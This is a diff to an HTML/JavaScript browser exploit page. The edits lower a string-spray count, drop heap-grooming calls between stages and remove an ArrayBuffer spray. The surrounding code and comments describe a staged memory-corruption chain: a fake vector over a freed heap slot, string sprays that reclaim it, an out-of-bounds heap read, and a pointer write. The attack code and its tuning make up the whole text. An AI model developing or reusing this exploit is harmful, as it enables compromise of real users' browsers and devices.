@@ -485,7 +485,7 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
   if (s2RangeMode === "cjk") s2UnicodeRange = "U+4E00-9FFF";
   else if (s2RangeMode === "latin") s2UnicodeRange = "U+0000-00FF";
   else if (s2RangeMode && s2RangeMode !== "none") s2UnicodeRange = s2RangeMode;
-  const strCount = Math.max(1, parseInt(params.get("strCount") || "1024", 10));
+  const strCount = Math.max(1, parseInt(params.get("strCount") || "512", 10));
   const doHuge = params.get("huge") !== "0";
   const s1Attempts = Math.max(1, parseInt(params.get("s1Attempts") || "5", 10));
   // Reliability: raise the per-page retry budgets after the 2026-12-18 failure
@@ -1656,7 +1656,6 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
      env151 root runs with six faulted in UMA/KQ.  TRIM frees this graph with
      the others before the KQ phase. */
 
-  groomHeap("s1→s2");
 
   // ---------------- Stage 2: fake FCF vector m_buffer=H0,cap=1,size=1 (retries) ----------------
   let r2 = null;
@@ -1750,10 +1749,6 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
        getter B fires before or after the vector append frees H0, the freed
        slot lands in a primed freelist where the next 0x80 alloc (the string
        spray) reclaims it predictably. */
-    var preMeasurePulse = new Array(128);
-    for (var pi = 0; pi < 128; pi++) preMeasurePulse[pi] = new ArrayBuffer(128);
-    preMeasurePulse = null;
-
     log("S2-MEASURE-BEGIN", "attempt=" + a + " H0=" + hex(H0) +
         " fake=cap1/size1 sprayFam=" + s2SprayFamily +
         " sprayBefore=" + (s2Sprayed ? 1 : 0) +
@@ -1817,7 +1812,7 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
       " cap=" + r2.cap + " size=" + r2.size + " primary=" + hex(r2.primary) +
       " thenCount=" + activeS2.getThenCount());
 
-  groomHeap("s2→s3");
+
 
   // ---------------- Stage 3: marker append at H0+0x14 (retries + AB check) ----------------
   let s3 = null;
@@ -1884,7 +1879,7 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
     return;
   }
 
-  groomHeap("s3→s4");
+
 
   // ---------------- Stage 4: m_data write at H0+8 -> 108-byte heap read (retries) ----------------
   const hitString = activeStringSpray[stringHit];
@@ -1936,7 +1931,7 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
     return;
   }
 
-  groomHeap("s4→s5");
+
 
   if (doHuge) {
     // Stage 5 writes a UniqueRef pointer at H0+4: its low 32 bits become the
